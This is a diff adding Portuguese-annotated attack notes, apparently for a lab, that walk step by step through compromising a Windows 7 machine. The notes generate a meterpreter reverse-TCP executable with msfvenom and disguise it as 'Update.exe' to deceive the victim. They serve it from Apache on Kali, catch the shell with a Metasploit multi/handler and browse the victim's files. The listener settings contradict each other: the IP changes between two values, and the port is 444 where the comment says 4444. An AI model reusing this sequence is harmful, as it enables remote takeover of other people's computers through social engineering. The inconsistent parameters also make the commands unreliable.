@@ -54,5 +54,22 @@ sessions 1 # comando para iniciar a interação com o host, ctrl c para deslogar
 msfvenom -p windows/meterpreter/reverse_tcp -a x86 --platform windows LHOST=192.168.0.106 LPORT=4444 -f exe -o Update.exe
 # comando que cria o executavel com o nome Update.exe, o nome pode ser outro com a finaliade de enaganar a pessoa e ela clicar
 #para a plataforma windows x86 de um ls para validar
+service apache2 start   #inicia o apache já vem instalado no Kali
+sudo cp Update.exe /var/www/html    #copia o arquivo Update.exe para o diretório html, acesse de um outro pc win7
+# pelo navegador o IP do kali e o nome do arquivo 192.168.0.106/Update.exe  baixe o arquivo, volte para o Kali e 
+# chame o msfconsole
+msfconsole
+use multi/handler   # chama o shell reverso modo tcp 
+set payload windows/meterpreter/reverse_tcp  #configura o payload reverso para windows
+info   # saber as opções que podem ser usadas
+set LHOST 192.168.0.107  # configura o kali para escutar a comunicação
+set LPORT 444  # o servidor vai escutar pela porta 4444
+run #comando para rodar o meterpreter, se aparecer TCP handler on significa que ele está escutando esperando 
+# que o virús seja executado no pc cliente no caso o arquivo Update.exe que foi criado, execute o virus,
+#após isso teremos acesso ao win7 se aparecer Meterpreter session 1 opened, valide com os comandos abaixo
+dir   # ver arquivos 
+cd .. # voltar para pastas anteriores da atual
+
+
 
 
